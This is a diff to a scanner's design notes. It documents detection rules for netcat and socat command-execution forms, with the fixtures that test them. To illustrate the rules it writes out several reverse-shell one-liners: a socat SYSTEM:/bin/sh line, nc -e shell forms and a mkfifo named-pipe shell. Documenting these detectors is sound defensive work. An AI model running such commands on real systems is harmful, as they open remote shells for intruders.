@@ -222,22 +222,32 @@ socat OPENSSL:host:443 SYSTEM:/bin/sh
 Two HIGH sink rules now catch them:
 
 - **netcat command execution.** `nc`, `ncat` or `netcat` (and the `nc.openbsd` /
-  `nc.traditional` alternates) with a `-e`/`-c`-style flag — matched
-  spelling-agnostically, so `-nve` and `-ne` count — or the `--exec` / `--sh-exec`
-  / `--lua-exec` long forms, whose value is a shell or interpreter (`/bin/sh`, a
-  bare `sh`/`bash`/`python`…). The flag needing a shell value is what separates it
-  from safe uses: a port check (`nc -vz host 443`, `nc -w 3 host 80`), a listener
+  `nc.traditional` alternates), bare or by path (`/usr/bin/nc`), with a
+  `-e`/`-c`-style flag (matched spelling-agnostically, so `-nve` and `-ne` count)
+  or the `--exec` / `--sh-exec` / `--lua-exec` long forms (`--exec=/bin/sh` too),
+  whose value is a program: any absolute path (`/bin/sh`, but also
+  `/usr/local/bin/serve`, so `nc -l -p 8080 -c /usr/local/bin/serve` FAILs) or a
+  bare `sh`/`bash`/`python`…. The flag needing a program value is what separates
+  it from safe uses: a port check (`nc -vz host 443`, `nc -w 3 host 80`), a listener
   (`nc -lvnp 4444`) and `ncat --ssl-cert cert.pem host 443` do not match, because
   their flags carry a port, a timeout or a file, not a shell. The leading
   non-word/non-dot guard stops a word ending in `nc` (`sync`, `func`) from tripping it.
 - **socat command execution.** A `socat` line with an `EXEC:` or `SYSTEM:` address
-  (either case) — the forms that run a program on the socket. A listener or tunnel
-  with no `EXEC`/`SYSTEM` (`socat TCP-LISTEN:8080,fork TCP:localhost:80`) and prose
-  about socat stay clean.
+  (either case), bare or quoted (`'EXEC:/bin/sh'`, `"exec:bash -li"`): the forms
+  that run a program on the socket. Any such address fires, so an inetd-style
+  server (`socat TCP-LISTEN:9000,fork EXEC:/usr/local/bin/handler`) FAILs too. A
+  listener or tunnel with no `EXEC`/`SYSTEM` (`socat TCP-LISTEN:8080,fork
+  TCP:localhost:80`) and prose about socat stay clean.
+
+Not covered: `netcat -e cmd.exe` (a bare non-shell program name) and the
+named-pipe form (`mkfifo f; sh -i < f 2>&1 | nc host port > f`), where nc itself
+carries no exec flag.
 
 None of Aeon's first-party skills use these forms, so no verdict changes. Fixtures:
-`malicious-nc-revshell` and `malicious-socat-revshell` (FAIL), `benign-nc-portcheck`
-(a port check and a plain tunnel, PASS).
+`malicious-nc-revshell`, `malicious-nc-revshell-path` (`/usr/bin/nc -e`),
+`malicious-socat-revshell` and `malicious-socat-revshell-quoted` (`'EXEC:/bin/sh'`)
+(FAIL), `benign-nc-portcheck` (port checks, bare and by path, and a plain tunnel,
+PASS).
 
 ## A note on query-string secrets
 
